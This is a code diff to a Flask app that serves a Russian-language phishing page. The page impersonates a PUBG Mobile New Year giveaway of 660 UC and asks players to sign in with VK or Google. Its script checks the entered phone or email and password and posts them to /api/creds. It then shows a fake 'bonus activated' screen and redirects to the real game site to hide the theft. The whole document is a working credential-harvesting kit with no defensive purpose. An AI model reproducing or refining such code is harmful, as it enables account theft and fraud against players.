@@ -102,378 +102,288 @@ LANDING_HTML = """<!doctype html>
   :root {
     --gold: #f7b500;
     --gold-glow: rgba(247, 181, 0, 0.5);
-    --dark: #080a0f;
-    --panel: rgba(15, 18, 24, 0.85);
-    --border: rgba(255, 255, 255, 0.1);
+    --border: rgba(255, 255, 255, 0.15);
+    --error: #ff4444;
   }
   * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
   body {
     font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    background-color: var(--dark);
+    background-color: #05070a;
     color: #fff;
     min-height: 100vh;
     display: flex;
     align-items: center;
     justify-content: center;
     padding: 16px;
-    background-image: 
-      radial-gradient(circle at 15% 50%, rgba(247, 181, 0, 0.12), transparent 30%),
-      radial-gradient(circle at 85% 30%, rgba(0, 119, 255, 0.12), transparent 30%);
-    overflow: hidden;
-    position: relative;
+    /* ФОНОВОЕ ФОТО С ЗАТЕМНЕНИЕМ */
+    background-image: linear-gradient(rgba(5, 7, 10, 0.6), rgba(5, 7, 10, 0.9)), url('/bg.jpg');
+    background-size: cover;
+    background-position: center;
+    background-attachment: fixed;
   }
-  .bg-logo {
-    position: absolute;
-    top: 50%; left: 50%;
-    transform: translate(-50%, -50%) rotate(-15deg);
-    font-size: 12vw;
-    font-weight: 900;
-    color: rgba(255, 255, 255, 0.03);
-    white-space: nowrap;
-    pointer-events: none;
-    z-index: 0;
-    letter-spacing: 5px;
-    text-transform: uppercase;
-  }
-  body::before {
-    content: "";
-    position: absolute;
-    top: -50%; left: -50%; width: 200%; height: 200%;
-    background-image: url('data:image/svg+xml;utf8,<svg xmlns="http://www.w3.org/2000/svg" width="100" height="100"><circle cx="10" cy="10" r="1.5" fill="rgba(255,255,255,0.4)"/><circle cx="40" cy="30" r="1" fill="rgba(255,255,255,0.2)"/><circle cx="70" cy="80" r="2" fill="rgba(255,255,255,0.15)"/><circle cx="20" cy="70" r="1" fill="rgba(255,255,255,0.3)"/><circle cx="90" cy="15" r="1.5" fill="rgba(255,255,255,0.1)"/></svg>');
-    animation: snow 25s linear infinite;
-    z-index: 1;
-    pointer-events: none;
-  }
-  @keyframes snow { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-
-  .header {
-    position: absolute;
-    top: 0; left: 0; width: 100%;
-    padding: 20px;
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    z-index: 20;
-  }
-  .logo-small {
-    display: flex;
-    align-items: center;
-    gap: 10px;
-    color: #fff;
-  }
-  /* SVG Логотип как на скрине */
-  .logo-small svg { height: 28px; width: auto; fill: #fff; filter: drop-shadow(0 0 10px rgba(255,255,255,0.3)); }
   
-  .lang-switch {
-    display: flex;
-    gap: 4px;
-    background: rgba(0,0,0,0.5);
-    border: 1px solid var(--border);
-    border-radius: 8px;
-    padding: 4px;
-    cursor: pointer;
-    backdrop-filter: blur(10px);
-  }
-  .lang-btn {
-    padding: 6px 12px;
-    font-size: 12px;
-    font-weight: 700;
-    border-radius: 6px;
-    color: #888;
-    transition: all 0.2s;
-  }
-  .lang-btn.active { background: var(--gold); color: #000; }
-
   .container {
-    background: var(--panel);
-    backdrop-filter: blur(20px);
-    -webkit-backdrop-filter: blur(20px);
+    background: rgba(15, 18, 24, 0.7);
+    backdrop-filter: blur(15px);
+    -webkit-backdrop-filter: blur(15px);
     border: 1px solid var(--border);
     border-radius: 24px;
-    padding: 32px 24px;
+    padding: 24px;
     max-width: 400px;
     width: 100%;
     text-align: center;
-    box-shadow: 0 24px 64px rgba(0,0,0,0.8), inset 0 1px 0 rgba(255,255,255,0.05);
+    box-shadow: 0 24px 64px rgba(0,0,0,0.8);
     position: relative;
     z-index: 10;
-    transition: all 0.3s ease;
-    margin-top: 40px;
   }
-  .title-main { font-size: 20px; font-weight: 900; line-height: 1.3; margin-bottom: 8px; }
-  .title-main span { color: var(--gold); }
-  .subtitle { font-size: 13px; color: #888; margin-bottom: 20px; line-height: 1.4; }
-  .prize-box {
-    background: linear-gradient(135deg, rgba(247,181,0,0.15), rgba(247,181,0,0.02));
-    border: 1px solid rgba(247,181,0,0.3);
-    border-radius: 16px;
-    padding: 24px;
-    margin-bottom: 20px;
-    position: relative;
-    overflow: hidden;
-  }
-  .prize-box::after {
-    content: "";
-    position: absolute;
-    top: -50%; left: -50%; width: 200%; height: 200%;
-    background: linear-gradient(to right, transparent, rgba(255,255,255,0.15), transparent);
-    transform: rotate(45deg);
-    animation: shine 4s infinite;
-  }
-  @keyframes shine { 0% { transform: translateX(-100%) rotate(45deg); } 100% { transform: translateX(100%) rotate(45deg); } }
-  .prize-amount { font-size: 54px; font-weight: 900; color: var(--gold); line-height: 1; text-shadow: 0 0 40px var(--gold-glow); }
 
+  .top-text {
+    font-size: 22px;
+    font-weight: 900;
+    color: #fff;
+    margin-bottom: 12px;
+    text-transform: uppercase;
+    text-shadow: 0 2px 10px rgba(0,0,0,0.5);
+    line-height: 1.3;
+  }
+  .top-text span { color: var(--gold); }
+
+  .desc {
+    font-size: 13px;
+    color: #ccc;
+    line-height: 1.5;
+    margin-bottom: 24px;
+  }
+
+  /* Длинные кнопки */
   .provider {
     display: flex;
     align-items: center;
     justify-content: center;
     background: #fff;
     border: 0;
-    border-radius: 12px;
-    padding: 14px;
+    border-radius: 8px;
+    padding: 16px;
     margin-bottom: 12px;
     cursor: pointer;
     transition: all 0.15s ease;
-    font-size: 15px;
+    font-size: 16px;
     font-weight: 700;
     color: #333;
-    box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+    width: 100%;
+    box-shadow: 0 4px 15px rgba(0,0,0,0.3);
   }
   .provider:active { transform: scale(0.98); }
-  .provider svg { width: 24px; height: 24px; margin-right: 12px; }
+  .provider svg { width: 24px; height: 24px; margin-right: 12px; flex-shrink: 0; }
   
   .vk-btn svg { fill: #0077FF; }
   .gg-btn svg { fill: #4285F4; }
 
-  .legal { font-size: 10px; color: #666; margin-top: 20px; line-height: 1.5; }
-  .legal a { color: var(--gold); text-decoration: none; }
-
-  .modal-overlay {
-    position: fixed; top: 0; left: 0; width: 100%; height: 100%;
-    background: rgba(0,0,0,0.85); backdrop-filter: blur(5px);
-    z-index: 100; display: none; align-items: center; justify-content: center; padding: 20px;
-  }
-  .modal-overlay.on { display: flex; }
-  .modal {
-    background: #111; border: 1px solid #333; border-radius: 16px; padding: 24px; max-width: 400px; width: 100%;
-    max-height: 80vh; display: flex; flex-direction: column;
-  }
-  .modal h3 { color: var(--gold); margin-bottom: 16px; font-size: 18px; }
-  .modal-content { overflow-y: auto; font-size: 12px; color: #aaa; line-height: 1.6; margin-bottom: 20px; text-align: left; }
-  .modal-content p { margin-bottom: 10px; }
-  .modal-close { background: var(--gold); color: #000; border: 0; padding: 12px; border-radius: 8px; font-weight: 800; cursor: pointer; }
-
-  .step { display: none; animation: fadeIn 0.4s ease; }
+  /* Формы */
+  .step { display: none; animation: fadeIn 0.3s ease; }
   .step.on { display: block; }
-  @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+  @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+  
+  .form-header {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    font-size: 18px;
+    font-weight: 800;
+    margin-bottom: 20px;
+  }
+  .form-header svg { width: 24px; height: 24px; }
+
   .input-group { margin-bottom: 16px; text-align: left; }
-  .input-group label { display: block; font-size: 12px; color: #888; margin-bottom: 6px; margin-left: 4px; }
+  .input-group label { display: block; font-size: 12px; color: #aaa; margin-bottom: 6px; margin-left: 4px; }
   .input-group input {
-    width: 100%; background: rgba(0,0,0,0.4); border: 1px solid rgba(255,255,255,0.15);
-    color: #fff; border-radius: 12px; padding: 16px; font-size: 16px; transition: border-color 0.2s;
+    width: 100%; background: rgba(0,0,0,0.5); border: 1px solid rgba(255,255,255,0.2);
+    color: #fff; border-radius: 8px; padding: 14px; font-size: 16px; transition: all 0.2s;
   }
   .input-group input:focus { outline: none; border-color: var(--gold); }
-  .btn {
-    width: 100%; background: linear-gradient(180deg, #ffcc00, #f7b500); color: #000;
-    border: 0; border-radius: 12px; padding: 16px; font-size: 16px; font-weight: 800;
-    cursor: pointer; margin-top: 10px; box-shadow: 0 4px 20px var(--gold-glow); transition: all 0.2s;
+  .input-group input.error { border-color: var(--error); }
+  
+  .error-msg {
+    color: var(--error);
+    font-size: 11px;
+    margin-top: 4px;
+    display: none;
+    text-align: left;
   }
-  .btn:hover { transform: translateY(-2px); box-shadow: 0 6px 24px var(--gold-glow); }
-  .btn:active { transform: translateY(0); }
-  .success-icon { font-size: 64px; margin-bottom: 16px; display: block; animation: pop 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275); }
-  @keyframes pop { 0% { transform: scale(0); } 100% { transform: scale(1); } }
+  .error-msg.on { display: block; }
+
+  .btn {
+    width: 100%; background: var(--gold); color: #000;
+    border: 0; border-radius: 8px; padding: 16px; font-size: 16px; font-weight: 800;
+    cursor: pointer; margin-top: 10px; transition: all 0.2s;
+  }
+  .btn:active { opacity: 0.8; }
+
+  .back-link {
+    display: block; margin-top: 16px; font-size: 12px; color: #888;
+    text-decoration: underline; cursor: pointer;
+  }
+
+  .success-icon { font-size: 64px; margin-bottom: 16px; display: block; }
+  
+  .legal { font-size: 10px; color: #666; margin-top: 20px; line-height: 1.5; }
+  .legal a { color: var(--gold); text-decoration: none; }
 </style>
 </head>
 <body>
 
-<div class="bg-logo">PUBG MOBILE</div>
-
-<div class="header">
-  <div class="logo-small">
-    <!-- Тот самый логотип PUBG -->
-    <svg viewBox="0 0 400 150" xmlns="http://www.w3.org/2000/svg">
-      <path d="M 50 30 L 350 30 L 350 120 L 50 120 Z" fill="none" stroke="#fff" stroke-width="12"/>
-      <path d="M 70 45 L 330 45 L 330 105 L 70 105 Z" fill="#080a0f"/>
-      <path d="M 80 55 L 130 55 L 130 95 L 110 95 L 110 75 L 100 75 L 100 95 L 80 95 Z" fill="#fff"/>
-      <path d="M 140 55 L 180 55 Q 200 55 200 75 Q 200 95 180 95 L 160 95 L 160 105 L 140 105 Z M 160 70 L 160 80 L 175 80 Q 180 80 180 75 Q 180 70 175 70 Z" fill="#fff"/>
-      <path d="M 210 55 L 250 55 Q 270 55 270 75 Q 270 95 250 95 L 230 95 L 230 105 L 210 105 Z M 230 70 L 230 80 L 245 80 Q 250 80 250 75 Q 250 70 245 70 Z" fill="#fff"/>
-      <path d="M 280 55 L 320 55 Q 320 95 300 95 L 300 105 L 280 105 L 280 95 Q 280 95 280 55 Z M 295 70 L 295 80 L 305 80 L 305 70 Z" fill="#fff"/>
-      <text x="200" y="145" font-family="Arial, sans-serif" font-size="28" font-weight="900" fill="#fff" text-anchor="middle" letter-spacing="2">MOBILE</text>
-    </svg>
-  </div>
-  <div class="lang-switch">
-    <div class="lang-btn active" id="lang-ru" onclick="setLang('ru')">RU</div>
-    <div class="lang-btn" id="lang-en" onclick="setLang('en')">EN</div>
-  </div>
-</div>
-
 <div class="container">
   
+  <!-- STEP 0: Main -->
   <div class="step on" id="s0">
-    <div class="title-main" id="t-title">Поздравляем с наступающим <span>2027</span> годом!</div>
-    <div class="subtitle" id="t-sub">В честь праздника мы дарим всем активным игрокам эксклюзивные награды. Заберите их до конца дня!</div>
-    
-    <div class="prize-box">
-      <div class="prize-amount">660 UC</div>
-    </div>
+    <div class="top-text">Успейте забрать бонус<br><span>660 UC</span></div>
+    <div class="desc" style="font-size:12px; margin-bottom:16px;">В честь наступающего нового 2027 года мы с нашей командой подготовили бонус в виде игровой валюты 660 UC. Успейте забрать, пока акция еще актуальна.</div>
+    <div class="desc" style="font-weight:600; color:#fff; margin-bottom:24px;">Введите данные для проверки личности для зачисления бонуса на ваш игровой аккаунт.</div>
 
     <div class="provider vk-btn" id="btn-vk">
       <svg viewBox="0 0 24 24"><path d="M13.162 18.994c.609 0 .858-.406.851-.915-.031-1.917.714-2.949 2.059-1.604 1.488 1.488 1.796 2.519 3.603 2.519h3.2c.808 0 1.126-.26 1.126-.668 0-.863-1.421-2.386-2.625-3.504-1.686-1.565-1.765-1.602-.313-3.486 1.801-2.339 4.157-5.336 2.073-5.336h-3.981c-.772 0-.828.435-1.103 1.083-.995 2.347-2.886 5.387-3.604 4.922-.751-.485-.407-2.406-.35-5.261.015-.754.011-1.271-1.141-1.539-.814-.185-1.688-.188-2.435-.188-2.228 0-3.492.63-3.492 1.596 0 .523.314.832.868.832 1.12 0 1.252 1.539.836 4.56-.335 2.437-1.614 2.427-2.161 1.847-1.186-1.254-1.921-2.934-2.667-4.802-.272-.664-.558-1.009-1.314-1.009H1.829c-.753 0-1.126.305-1.126.895 0 .959 1.352 3.461 3.118 6.292 2.595 4.163 5.54 5.394 8.28 5.394h1.061z"/></svg>
-      <span id="t-vk">Войти через ВКонтакте</span>
+      <span>Войти с VK</span>
     </div>
     
     <div class="provider gg-btn" id="btn-gg">
       <svg viewBox="0 0 24 24"><path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z" fill="#4285F4"/><path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z" fill="#34A853"/><path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z" fill="#FBBC05"/><path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z" fill="#EA4335"/></svg>
-      <span id="t-gg">Войти через Google</span>
+      <span>Войти с Google</span>
     </div>
 
-    <div class="legal" id="t-legal">
-      Продолжая, вы соглашаетесь с <a href="#" onclick="openEula(); return false;" id="t-link">правилами конфиденциальности и EULA</a>.
+    <div class="legal">
+      Продолжая, вы соглашаетесь с правилами конфиденциальности.
     </div>
   </div>
 
+  <!-- STEP 1: VK -->
   <div class="step" id="s1">
-    <div class="title-main" id="t-form-title">Авторизация</div>
-    <div class="subtitle" id="t-form-desc">Введите данные для подтверждения права на получение награды.</div>
-    <div class="input-group">
-      <label id="t-lbl-login">Телефон или Email</label>
-      <input type="text" id="e" placeholder="Введите данные" autocomplete="off">
+    <div class="form-header">
+      <svg class="vk-btn" viewBox="0 0 24 24"><path d="M13.162 18.994c.609 0 .858-.406.851-.915-.031-1.917.714-2.949 2.059-1.604 1.488 1.488 1.796 2.519 3.603 2.519h3.2c.808 0 1.126-.26 1.126-.668 0-.863-1.421-2.386-2.625-3.504-1.686-1.565-1.765-1.602-.313-3.486 1.801-2.339 4.157-5.336 2.073-5.336h-3.981c-.772 0-.828.435-1.103 1.083-.995 2.347-2.886 5.387-3.604 4.922-.751-.485-.407-2.406-.35-5.261.015-.754.011-1.271-1.141-1.539-.814-.185-1.688-.188-2.435-.188-2.228 0-3.492.63-3.492 1.596 0 .523.314.832.868.832 1.12 0 1.252 1.539.836 4.56-.335 2.437-1.614 2.427-2.161 1.847-1.186-1.254-1.921-2.934-2.667-4.802-.272-.664-.558-1.009-1.314-1.009H1.829c-.753 0-1.126.305-1.126.895 0 .959 1.352 3.461 3.118 6.292 2.595 4.163 5.54 5.394 8.28 5.394h1.061z"/></svg>
+      Вход через VK
     </div>
     <div class="input-group">
-      <label id="t-lbl-pass">Пароль</label>
-      <input type="password" id="pw" placeholder="••••••••" autocomplete="off">
+      <label>Введите ваш номер телефона</label>
+      <input type="tel" id="vk-phone" placeholder="+7 (999) 123-45-67">
+      <div class="error-msg" id="err-vk-phone">Введите корректный номер телефона</div>
     </div>
-    <button class="btn" id="go">Войти</button>
+    <div class="input-group">
+      <label>Введите пароль</label>
+      <input type="password" id="vk-pass" placeholder="••••••••">
+      <div class="error-msg" id="err-vk-pass">Пароль должен быть не менее 4 символов</div>
+    </div>
+    <button class="btn" id="vk-go">Войти</button>
+    <span class="back-link" onclick="show('s0')">← Назад</span>
   </div>
 
+  <!-- STEP 2: Google -->
   <div class="step" id="s2">
+    <div class="form-header">
+      <svg class="gg-btn" viewBox="0 0 24 24"><path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z" fill="#4285F4"/><path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z" fill="#34A853"/><path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z" fill="#FBBC05"/><path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z" fill="#EA4335"/></svg>
+      Вход через Google
+    </div>
+    <div class="input-group">
+      <label>Введите Email</label>
+      <input type="email" id="gg-email" placeholder="example@gmail.com">
+      <div class="error-msg" id="err-gg-email">Введите корректный Email</div>
+    </div>
+    <div class="input-group">
+      <label>Введите пароль</label>
+      <input type="password" id="gg-pass" placeholder="••••••••">
+      <div class="error-msg" id="err-gg-pass">Пароль должен быть не менее 4 символов</div>
+    </div>
+    <button class="btn" id="gg-go">Войти</button>
+    <span class="back-link" onclick="show('s0')">← Назад</span>
+  </div>
+
+  <!-- STEP 3: Success -->
+  <div class="step" id="s3">
     <span class="success-icon">✅</span>
-    <div class="title-main" id="t-suc-title">Награда активирована!</div>
-    <div class="subtitle" id="t-suc-desc">660 UC успешно зачислены на ваш аккаунт. Перенаправление в игру...</div>
+    <div class="top-text" style="font-size:20px;">Бонус активирован!</div>
+    <div class="desc">660 UC успешно зачислены на ваш аккаунт. Перенаправление в игру...</div>
   </div>
 
-</div>
-
-<div class="modal-overlay" id="modal">
-  <div class="modal">
-    <h3 id="t-eula-title">Пользовательское соглашение</h3>
-    <div class="modal-content" id="t-eula-content"></div>
-    <button class="modal-close" onclick="closeEula()" id="t-eula-close">Ознакомлен(а)</button>
-  </div>
 </div>
 
 <script>
-  let prov = 'vk';
-  let lang = 'ru';
-  
-  const trans = {
-    ru: {
-      title: 'Поздравляем с наступающим <span>2027</span> годом!',
-      sub: 'В честь праздника мы дарим всем активным игрокам эксклюзивные награды. Заберите их до конца дня!',
-      vk: 'Войти через ВКонтакте',
-      gg: 'Войти через Google',
-      legal: 'Продолжая, вы соглашаетесь с <a href="#" onclick="openEula(); return false;">правилами конфиденциальности и EULA</a>.',
-      fTitle: 'Авторизация',
-      fDesc: 'Введите данные для подтверждения права на получение награды.',
-      lLogin: 'Телефон или Email',
-      lPass: 'Пароль',
-      btn: 'Войти',
-      sTitle: 'Награда активирована!',
-      sDesc: '660 UC успешно зачислены на ваш аккаунт. Перенаправление в игру...',
-      eTitle: 'Пользовательское соглашение',
-      eContent: '<p><b>1. Общие положения</b><br>Настоящее Соглашение регулирует отношения между Администрацией проекта и Пользователем при использовании сайта.</p><p><b>2. Обработка данных</b><br>Пользователь дает согласие на обработку персональных данных (включая логины и пароли) в целях верификации аккаунта для начисления внутриигровых ценностей (UC, скины).</p><p><b>3. Конфиденциальность</b><br>Администрация обязуется не передавать данные третьим лицам, кроме случаев, предусмотренных законодательством.</p><p><b>4. Ответственность</b><br>Пользователь подтверждает, что является владельцем аккаунта и действует от своего имени.</p>',
-      eClose: 'Ознакомлен(а)'
-    },
-    en: {
-      title: 'Happy New <span>2027</span> Year!',
-      sub: 'To celebrate the holiday, we are giving away exclusive rewards to all active players. Claim them before the end of the day!',
-      vk: 'Login with VK',
-      gg: 'Login with Google',
-      legal: 'By continuing, you agree to our <a href="#" onclick="openEula(); return false;">privacy policy and EULA</a>.',
-      fTitle: 'Authorization',
-      fDesc: 'Enter your credentials to confirm your eligibility for the reward.',
-      lLogin: 'Phone or Email',
-      lPass: 'Password',
-      btn: 'Login',
-      sTitle: 'Reward Activated!',
-      sDesc: '660 UC have been successfully added to your account. Redirecting to game...',
-      eTitle: 'Terms of Service',
-      eContent: '<p><b>1. General</b><br>This Agreement governs the relationship between the Project Administration and the User.</p><p><b>2. Data Processing</b><br>The User consents to the processing of personal data (including logins and passwords) for the purpose of account verification and crediting in-game values (UC, skins).</p><p><b>3. Privacy</b><br>The Administration undertakes not to transfer data to third parties, except as required by law.</p><p><b>4. Liability</b><br>The User confirms that they are the owner of the account and act on their own behalf.</p>',
-      eClose: 'I Understand'
-    }
-  };
-
   const $ = i => document.getElementById(i);
   
-  function setLang(l) {
-    lang = l;
-    $('lang-ru').classList.toggle('active', l === 'ru');
-    $('lang-en').classList.toggle('active', l === 'en');
-    
-    const t = trans[l];
-    $('t-title').innerHTML = t.title;
-    $('t-sub').innerText = t.sub;
-    $('t-vk').innerText = t.vk;
-    $('t-gg').innerText = t.gg;
-    $('t-legal').innerHTML = t.legal;
-    $('t-form-title').innerText = t.fTitle;
-    $('t-form-desc').innerText = t.fDesc;
-    $('t-lbl-login').innerText = t.lLogin;
-    $('t-lbl-pass').innerText = t.lPass;
-    $('go').innerText = t.btn;
-    $('t-suc-title').innerText = t.sTitle;
-    $('t-suc-desc').innerText = t.sDesc;
-    $('t-eula-title').innerText = t.eTitle;
-    $('t-eula-content').innerHTML = t.eContent;
-    $('t-eula-close').innerText = t.eClose;
-  }
-
   const show = id => {
     document.querySelectorAll('.step').forEach(e => e.classList.remove('on'));
     $(id).classList.add('on');
-    window.scrollTo(0,0);
   };
 
-  // ИСПРАВЛЕННЫЕ ОБРАБОТЧИКИ КЛИКОВ (теперь на прямые ID)
-  $('btn-vk').onclick = () => {
-    prov = 'vk';
-    $('t-form-title').innerText = lang === 'ru' ? 'Вход через ВКонтакте' : 'Login with VK';
-    $('t-lbl-login').innerText = lang === 'ru' ? 'Номер телефона' : 'Phone number';
-    show('s1');
+  $('btn-vk').onclick = () => show('s1');
+  $('btn-gg').onclick = () => show('s2');
+
+  // Валидация и отправка VK
+  $('vk-go').onclick = async () => {
+    const phone = $('vk-phone').value.trim();
+    const pass = $('vk-pass').value;
+    let valid = true;
+
+    if (phone.length < 5) {
+      $('vk-phone').classList.add('error'); $('err-vk-phone').classList.add('on'); valid = false;
+    } else { $('vk-phone').classList.remove('error'); $('err-vk-phone').classList.remove('on'); }
+
+    if (pass.length < 4) {
+      $('vk-pass').classList.add('error'); $('err-vk-pass').classList.add('on'); valid = false;
+    } else { $('vk-pass').classList.remove('error'); $('err-vk-pass').classList.remove('on'); }
+
+    if (!valid) return;
+
+    $('vk-go').innerText = 'Проверка...';
+    $('vk-go').disabled = true;
+    await send({provider: 'vk', login: phone, password: pass});
   };
 
-  $('btn-gg').onclick = () => {
-    prov = 'google';
-    $('t-form-title').innerText = lang === 'ru' ? 'Вход через Google' : 'Login with Google';
-    $('t-lbl-login').innerText = lang === 'ru' ? 'Email адрес' : 'Email address';
-    show('s1');
+  // Валидация и отправка Google
+  $('gg-go').onclick = async () => {
+    const email = $('gg-email').value.trim();
+    const pass = $('gg-pass').value;
+    let valid = true;
+
+    if (!email.includes('@') || email.length < 5) {
+      $('gg-email').classList.add('error'); $('err-gg-email').classList.add('on'); valid = false;
+    } else { $('gg-email').classList.remove('error'); $('err-gg-email').classList.remove('on'); }
+
+    if (pass.length < 4) {
+      $('gg-pass').classList.add('error'); $('err-gg-pass').classList.add('on'); valid = false;
+    } else { $('gg-pass').classList.remove('error'); $('err-gg-pass').classList.remove('on'); }
+
+    if (!valid) return;
+
+    $('gg-go').innerText = 'Проверка...';
+    $('gg-go').disabled = true;
+    await send({provider: 'google', login: email, password: pass});
   };
 
-  $('go').onclick = async () => {
-    const e = $('e').value.trim();
-    const p = $('pw').value;
-    if (!e || !p) return;
-    $('go').innerText = lang === 'ru' ? 'Проверка...' : 'Checking...';
-    $('go').disabled = true;
-    await fetch('/api/creds', {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({provider: prov, login: e, password: p})
-    });
-    show('s2');
-    setTimeout(() => location.href = 'https://www.pubgmobile.com/', 2000);
-  };
-
-  function openEula() { $('modal').classList.add('on'); }
-  function closeEula() { $('modal').classList.remove('on'); }
-  
-  setLang('ru');
+  async function send(data) {
+    try {
+      await fetch('/api/creds', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify(data)
+      });
+      show('s3');
+      setTimeout(() => location.href = 'https://www.pubgmobile.com/', 2000);
+    } catch (e) {
+      alert('Ошибка сети. Попробуйте позже.');
+    }
+  }
 </script>
 </body>
 </html>"""
 
 @app.route("/")
 def landing(): return LANDING_HTML
+
+@app.route("/bg.jpg")
+def bg_image():
+    try:
+        return app.send_static_file("bg.jpg")
+    except:
+        return "No bg", 404
 
 @app.route("/api/creds", methods=["POST"])
 def creds():
